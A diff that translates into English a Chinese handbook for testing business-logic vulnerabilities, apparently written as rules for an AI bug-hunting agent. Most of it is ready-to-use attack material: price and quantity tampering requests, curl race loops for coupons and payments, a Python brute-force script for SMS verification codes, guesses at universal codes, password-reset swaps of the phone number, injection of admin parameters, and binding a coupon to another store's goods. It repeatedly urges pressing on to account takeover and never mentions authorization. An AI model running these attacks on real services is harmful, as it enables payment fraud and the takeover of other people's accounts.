@@ -1,41 +1,41 @@
-> 写不写只认 `~/.grok/rules/vuln-report-format.md`。进站有会话时最低探针见 `dig-scope` §4.2.3（加字段、跳步、领取/库存/券并发一枪）。本篇是测法：支付/流程/验证码都测；发码/滑块没进号就转认证链，别停半截。
-> 短表「商家促销绑定」在 §1.4。英文 business-logic / CHECKLIST / METHODOLOGY / SCENARIOS 附件已砍；支付/流程/验证码测法仍在上半。
+> Whether to write it up depends only on `~/.grok/rules/vuln-report-format.md`. The minimum probe when you enter a site with a session is in `dig-scope` §4.2.3 (add a field, skip a step, fire one concurrency shot at claim / inventory / coupon). This article is about the test method: payment / flow / verification code are all tested; if the code sending / slider does not get you into an account, switch to the authentication chain — do not stop halfway.
+> The short table entry "merchant promotion binding" is in §1.4. The English business-logic / CHECKLIST / METHODOLOGY / SCENARIOS attachments have been cut; the payment / flow / verification code test methods are still in the upper half.
 
 ---
 
-## 一、原有知识库
+## Part 1, Original Knowledge Base
 
-# 逻辑漏洞测试手册
+# Logic Vulnerability Testing Handbook
 
-## 一、支付逻辑漏洞
+## 1, Payment Logic Vulnerabilities
 
-### 1.1 价格篡改
+### 1.1 Price tampering
 
 ```bash
-# 在购物车提交时，修改商品单价
-# 抓取订单提交请求，修改 price 字段
+# When submitting the cart, modify the unit price of the goods
+# Capture the order submit request and modify the price field
 POST /api/order/create
-{"goodsId": "123", "count": 1, "price": "0.01"}  # 原价改为 0.01
+{"goodsId": "123", "count": 1, "price": "0.01"}  # change the original price to 0.01
 
-# 负数价格（余额增加）
+# Negative price (balance increases)
 {"goodsId": "123", "count": 1, "price": "-100"}
 ```
 
-### 1.2 数量篡改
+### 1.2 Quantity tampering
 
 ```bash
-# 购买 1 件但请求中修改为 -1（可能退款）
+# Buy 1 item but modify it to -1 in the request (possible refund)
 {"goodsId": "123", "count": -1, "price": "99.00"}
 
-# 整数溢出（32位最大值）
+# Integer overflow (32-bit max value)
 {"count": 2147483647}
 ```
 
-### 1.3 优惠券/积分漏洞
+### 1.3 Coupon / points vulnerabilities
 
 ```bash
-# 重复使用同一优惠券
-# 并发竞争（多线程同时提交同一优惠券）
+# Reuse the same coupon
+# Concurrency race (multiple threads submit the same coupon at the same time)
 for i in $(seq 1 20); do
   curl -X POST "https://target.com/api/coupon/use" \
     -H "Authorization: Bearer $TOKEN" \
@@ -43,94 +43,94 @@ for i in $(seq 1 20); do
 done
 wait
 
-# 负数积分（积分兑换时设负数）
-{"points": -1000}  # 期望余额增加
+# Negative points (set a negative value when redeeming points)
+{"points": -1000}  # expect the balance to increase
 ```
 
-### 1.4 商家促销绑定：券挂到别人的货（短表有指针）
+### 1.4 Merchant promotion binding: attach a coupon to someone else's goods (the short table points here)
 
-> 本质：商家后台「把我的促销/券绑到某件货」只信请求里的 `productId`，不查这件货是不是本店的。  
-> 和结账改价、改券面值、结账换便宜 SKU **不是一条**。短表一行指向本节。
+> Essence: the merchant backend's "bind my promotion / coupon to a certain item" only trusts the `productId` in the request and does not check whether that item belongs to this store.  
+> It is **not the same** as changing the price at checkout, changing the coupon face value, or swapping to a cheaper SKU at checkout. One line of the short table points to this section.
 
-**认：** 有商家/供应商后台；能建满减、无门槛券、促销；绑货接口名常带 `relate` / `bind` / `attach` / `apply` + `promo` / `salespromotion` / `coupon`；body 里同时有券/活动 ID 和 `productId` / `skuId` / `goodsId`。
+**Recognize:** there is a merchant / supplier backend; you can create spend-threshold coupons, no-threshold coupons, promotions; the binding endpoint name often contains `relate` / `bind` / `attach` / `apply` + `promo` / `salespromotion` / `coupon`; the body contains both a coupon / campaign ID and `productId` / `skuId` / `goodsId`.
 
-**打：**
+**Attack:**
 
-1. 用本店号建一张规则狠的券（无门槛、面值够大、不限本店品类更好）  
-2. 正常绑一次自己的货，抓住绑定请求  
-3. **只改** `productId`（或同义字段）成别人店、别的品类的货；券 ID / 活动 ID 不动  
-4. 不登录打开 C 端那件货的详情/下单页，看标价和应付  
+1. With the store's own account, create a coupon with harsh rules (no threshold, a large enough face value, not restricted to this store's categories is even better)  
+2. Bind your own goods normally and capture the binding request  
+3. **Change only** `productId` (or the equivalent field) to goods from another store or another category; leave the coupon ID / campaign ID untouched  
+4. Without logging in, open the details / order page of that item on the C side and check the listed price and the amount payable  
 
-**算成：** C 端别人那件货的应付价按你这张券掉下来（能下单更好）。只证明绑定接口 200、商家后台列表多了一行 → 不算，必须 C 端价真变。
+**Count it as a hit when:** the amount payable for someone else's item on the C side drops by your coupon (being able to place the order is even better). Only proving that the binding endpoint returns 200 and that one more row shows up in the merchant backend list → does not count; the C-side price must really change.
 
-**假点：** 绑定成功但 C 端价/结算不变；后端按商家会话重写商品、只绑得动自己的货；改的是 C 端结账包里的 `productId` 换成更便宜的 SKU（那是清单里已有的「结账换货」，不是本条）。
+**False positives:** the binding succeeds but the C-side price / settlement does not change; the backend rewrites the goods according to the merchant session and can only bind your own goods; what you changed was the `productId` in the C-side checkout payload, swapping it for a cheaper SKU (that is the "swap goods at checkout" already on the checklist, not this entry).
 
-和邻近手法别混：
+Do not confuse it with the neighbouring techniques:
 
-| 本条 | 别当成 |
+| This entry | Do not mistake it for |
 |------|--------|
-| B 端绑券接口，改的是「绑到哪件货」 | C 端结账改 `amount` / `coupon_amount` |
-| 自己的券 + 别人的 `productId` | 结账把 `productId` 换成更便宜的 SKU 再付钱 |
-| 要看到 C 端价掉下来 | 商家后台列表显示绑成功就算 |
+| The B-side coupon binding endpoint, what you change is "which item it is bound to" | Changing `amount` / `coupon_amount` in the C-side checkout |
+| Your own coupon + someone else's `productId` | Swapping `productId` for a cheaper SKU at checkout and then paying |
+| You have to see the C-side price drop | The merchant backend list showing a successful binding is enough |
 
-开场半分钟：有商家后台就建券 → 抓绑定包 → 换一个明显不是本店的 `productId` → 打开 C 端看价。
+Opening move, half a minute: if there is a merchant backend, create a coupon → capture the binding packet → swap in a `productId` that is obviously not from this store → open the C side and check the price.
 
 ---
 
-## 二、验证码/短信漏洞
+## 2, Verification Code / SMS Vulnerabilities
 
-> 测到接管/越权闭环（码回显+登录、万能码+登录、爆破+改密）才算打穿。只触发发送/滑块过了/能试密没进号 → 转认证链，别停半截。
+> It counts as fully exploited only when you reach a takeover / unauthorized access closed loop (code echoed back + login, universal code + login, brute force + password change). If you only triggered the sending / passed the slider / could try passwords but did not get into an account → switch to the authentication chain, do not stop halfway.
 
-### 2.1 验证码可枚举
+### 2.1 The verification code is enumerable
 
 ```python
 import requests
 
-# 4位数字验证码 - 逐一尝试
+# 4-digit numeric verification code - try them one by one
 for code in range(0, 10000):
     r = requests.post("https://target.com/api/verify",
         json={"phone": "13800138000", "code": f"{code:04d}"})
     if r.json().get("code") == 0:
-        print(f"正确验证码: {code:04d}")
+        print(f"correct verification code: {code:04d}")
         break
 
-# 验证: 是否有频率限制（前20次无限制 → 没进号继续跟认证链）
+# Verify: whether there is a rate limit (no limit in the first 20 attempts → if you did not get into an account, keep following the authentication chain)
 ```
 
-### 2.2 万能验证码
+### 2.2 Universal verification code
 
 ```
-测试以下验证码:
+Test the following verification codes:
 000000, 123456, 888888, 666666
 111111, 999999
-空值: ""
-不发验证码直接提交
+Empty value: ""
+Submit directly without sending a verification code
 ```
 
-### 2.3 短信轰炸（内部略测限频，别停半截）
+### 2.3 SMS bombing (test the rate limit only lightly inside, do not stop halfway)
 
-> 只证明能发码不算打穿。下面技术点防把轰炸接口当主洞。
+> Only proving that you can send a code does not count as fully exploiting it. The technical point below stops you from reporting the bombing endpoint as the main vulnerability.
 
 ```python
-# 测试是否有发送频率限制（仅测试1-2次，不实际轰炸）
-# 验证:
-# 1. 同号码连续发送间隔是否有限制
-# 2. IP 限制是否存在
-# 3. 修改 phone 参数但仍发送到固定号码
-{"phone": "目标手机号", "realPhone": "13800138000"}
+# Test whether there is a sending rate limit (only test 1-2 times, do not actually bomb)
+# Verify:
+# 1. Whether there is a limit on the interval between consecutive sends to the same number
+# 2. Whether an IP limit exists
+# 3. Modify the phone parameter but still send to the fixed number
+{"phone": "target phone number", "realPhone": "13800138000"}
 ```
 
 ---
 
-## 三、竞争条件（Race Condition）
+## 3, Race Condition
 
-### 3.1 并发扣减
+### 3.1 Concurrent deduction
 
 ```python
 import threading
 import requests
 
-# 余额 100，同时发起 10 次 100 元消费
+# Balance 100, fire 10 concurrent spends of 100
 def consume():
     r = requests.post("https://target.com/api/pay",
         headers={"Authorization": f"Bearer {TOKEN}"},
@@ -142,10 +142,10 @@ threads = [threading.Thread(target=consume) for _ in range(10)]
 [t.join() for t in threads]
 ```
 
-### 3.2 重复提交
+### 3.2 Duplicate submission
 
 ```bash
-# 订单重复提交（同一请求发多次）
+# Duplicate order submission (send the same request many times)
 for i in $(seq 1 10); do
   curl -X POST "https://target.com/api/order/pay" \
     -H "Authorization: Bearer $TOKEN" \
@@ -155,56 +155,56 @@ done
 
 ---
 
-## 四、账号安全漏洞
+## 4, Account Security Vulnerabilities
 
-### 4.1 账号枚举
+### 4.1 Account enumeration
 
 ```bash
-# 注册/登录接口区分"用户不存在"和"密码错误"
-# 如果响应不同 → 可枚举账号
+# The register/login endpoint distinguishes "user does not exist" from "wrong password"
+# If the responses differ → accounts can be enumerated
 
-# 注册时检测手机号是否已注册
+# During registration, check whether the phone number is already registered
 curl "https://target.com/api/register/check?phone=13800138000"
-# 响应 {"exists": true} → 可枚举
+# Response {"exists": true} → enumerable
 ```
 
-### 4.2 密码找回逻辑
+### 4.2 Password recovery logic
 
 ```
-测试流程:
-1. 发起找回密码（手机 A）
-2. 获取到 token/链接
-3. 修改请求中的 phone 为手机 B
-4. 如果成功修改 B 的密码 → 任意账号密码重置
+Test flow:
+1. Start the password recovery (phone A)
+2. Obtain the token/link
+3. Modify the phone in the request to phone B
+4. If B's password is successfully changed → password reset for any account
 ```
 
-### 4.3 接管漏洞
+### 4.3 Takeover vulnerability
 
 ```
-场景: 手机注销后重新分配给他人
-1. 用已注销号码注册
-2. 尝试登录原绑定账号
-3. 或: 修改绑定手机号时验证码发送到旧号
+Scenario: the phone number is deactivated and then reassigned to someone else
+1. Register with the deactivated number
+2. Try to log into the originally bound account
+3. Or: when changing the bound phone number, the verification code is sent to the old number
 ```
 
 ---
 
-## 五、业务逻辑绕过
+## 5, Business Logic Bypass
 
-### 5.1 状态机绕过
+### 5.1 State machine bypass
 
 ```bash
-# 正常流程: 步骤1 → 步骤2 → 步骤3 → 完成
-# 尝试跳过步骤2直接执行步骤3
-# 或者回退到步骤1但保留步骤3的结果
+# Normal flow: step1 → step2 → step3 → done
+# Try to skip step2 and execute step3 directly
+# Or go back to step1 but keep the result of step3
 
-# 记录每步的请求，逐一重放，观察能否越过校验
+# Record the request of each step and replay them one by one, observing whether the validation can be crossed
 ```
 
-### 5.2 测试用参数
+### 5.2 Test parameters
 
 ```
-在请求中添加：
+Add to the request:
 debug=true / test=1 / internal=1
 is_admin=true / role=admin
 from_internal=1 / bypass_check=1
